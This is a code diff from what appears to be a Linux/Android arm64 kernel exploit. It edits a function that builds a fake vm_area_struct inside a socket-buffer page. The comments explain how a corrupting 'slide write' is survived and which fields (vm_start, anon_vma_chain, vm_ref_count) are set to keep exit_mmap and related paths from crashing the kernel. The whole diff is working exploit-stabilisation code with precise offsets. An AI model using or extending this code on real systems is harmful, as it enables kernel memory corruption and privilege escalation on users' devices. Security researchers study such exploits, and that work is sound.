@@ -378,10 +378,29 @@ static void put_leak_structs(unsigned char *p, uintptr_t pb) {
   unsigned char *d2p = p + LEAK_D2_OFF;
   unsigned char *m = p + LEAK_MNT_OFF;
 
-  put64(v, 0x00, 0x1000);   /* vm_start */
-  put64(v, 0x08, 0x2000);   /* vm_end */
+  /* vm_start = round_up(mm, PMD_SIZE): the shape-0 slide write's side write
+   * stores the write TARGET into vma->vm_end (vma+8), and the target is
+   * &mm->mmap == mm (MM_MMAP_OFF == 0).  So after the slide the fake vma has
+   * vm_end == mm.  With a small vm_start, exit_mmap()/unmap_vmas() walks the
+   * huge range [vm_start, mm) and Oopses (seen: lmkd kills the paused worker
+   * later -> unmap_page_range -> kernel panic -> reboot).  vm_start >= vm_end
+   * makes unmap_single_vma() return early, and a PMD-aligned vm_start > mm-1
+   * also makes free_pgd_range() (floor=ceiling=0 on arm64) return at its
+   * `if (addr > end - 1) return;` check. */
+  put64(v, 0x00, (mm + 0x1fffff) & ~0x1fffffull); /* vm_start (>= vm_end) */
+  put64(v, 0x08, 0x2000);   /* vm_end (clobbered to mm by the side write) */
   put64(v, 0x10, 0);        /* vm_next */
   put64(v, 0x40, mm);       /* vm_mm */
+  /* exit_mmap -> free_pgtables -> unlink_anon_vmas walks
+   * vma->anon_vma_chain (list_head @0x78) with list_for_each_entry_safe;
+   * zeroed next/prev would dereference a near-NULL pointer.  Make the list
+   * empty (self-pointing). */
+  put64(v, 0x78, pb + LEAK_VMA_OFF + 0x78);  /* anon_vma_chain.next */
+  put64(v, 0x80, pb + LEAK_VMA_OFF + 0x78);  /* anon_vma_chain.prev */
+  /* vm_ref_count @0xc4 (CONFIG_SPECULATIVE_PAGE_FAULT=y): put_vma() does
+   * atomic_dec_and_test(); keep it != 1 so a decrement can never reach 0
+   * (that would vm_area_free() a pointer inside the skb payload page). */
+  put32(v, 0xc4, 2);
   /* VM_PFNMAP: smap_gather_stats' walk_page_test() skips the page walk
    *   (otherwise vm_end==mm+kernel ptr gives a huge range);
    * VM_DONTCOPY: dup_mmap() skips this vma on any fork. */
